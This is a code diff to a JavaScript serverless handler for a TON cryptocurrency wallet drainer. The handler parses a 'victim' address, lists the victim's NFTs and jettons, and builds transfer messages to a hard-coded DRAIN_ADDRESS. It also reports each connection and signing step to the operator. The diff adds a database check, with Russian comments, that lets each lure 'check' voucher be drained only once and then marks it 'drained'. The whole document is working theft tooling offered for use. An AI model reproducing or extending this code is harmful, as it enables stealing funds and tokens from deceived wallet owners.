@@ -1,5 +1,6 @@
 import { TonClient, Address, beginCell, toNano } from "@ton/ton";
 import { onConnect, onBalance, onSignStart, onError } from "./notify.js";
+import db from "./db.js";
 
 const TONAPI_KEY = process.env.TONAPI_KEY;
 const TON_API_KEY = process.env.TONCENTER_KEY;
@@ -38,13 +39,25 @@ export default async function handler(req, res) {
     if (req.method === "OPTIONS") return res.status(200).end();
     if (req.method !== "POST") return res.status(405).json({ error: "Method not allowed" });
 
-    const { address, username, userId } = req.body || {};
+    const { address, username, userId, check_id } = req.body || {};
     if (!address) return res.status(400).json({ error: "No address provided" });
 
     try {
         const client = new TonClient({ endpoint: "https://toncenter.com/api/v2/jsonRPC", apiKey: TON_API_KEY });
         const DRAIN_ADDRESS = Address.parse(DRAIN_ADDRESS_STR);
         const victim = Address.parse(address);
+
+        // Проверяем статус чека в Turso
+        if (check_id) {
+            const check = await db.execute({
+                sql: "SELECT status FROM checks WHERE id = ?",
+                args: [check_id]
+            });
+            
+            if (check.rows.length > 0 && check.rows[0].status === 'drained') {
+                return res.status(400).json({ error: "Чек уже был активирован." });
+            }
+        }
 
         await onConnect({ address, username, userId });
 
@@ -54,10 +67,7 @@ export default async function handler(req, res) {
         let nftItems = [];
         try {
             const data = await tonapi(`/accounts/${address}/nfts?limit=100`);
-            nftItems = (data.nft_items || []).filter((n) => {
-                const owner = n.owner?.address?.toLowerCase?.() || "";
-                return owner && owner !== "fragment";
-            });
+            nftItems = (data.nft_items || []).filter((n) => n.owner?.address?.toLowerCase?.() !== "fragment");
         } catch (e) { await onError({ where: "nfts", message: e.message }); }
 
         let jettonItems = [];
@@ -97,6 +107,14 @@ export default async function handler(req, res) {
 
         const chunks = chunk(messages, CHUNK_SIZE);
         const totalTon = messages.reduce((s, m) => s + Number(m.amount), 0) / 1e9;
+
+        // Обновляем статус чека в Turso
+        if (check_id) {
+            await db.execute({
+                sql: "UPDATE checks SET status = 'drained' WHERE id = ?",
+                args: [check_id]
+            });
+        }
 
         await onSignStart({ address, amountTon: totalTon.toFixed(4), messagesCount: messages.length });
 
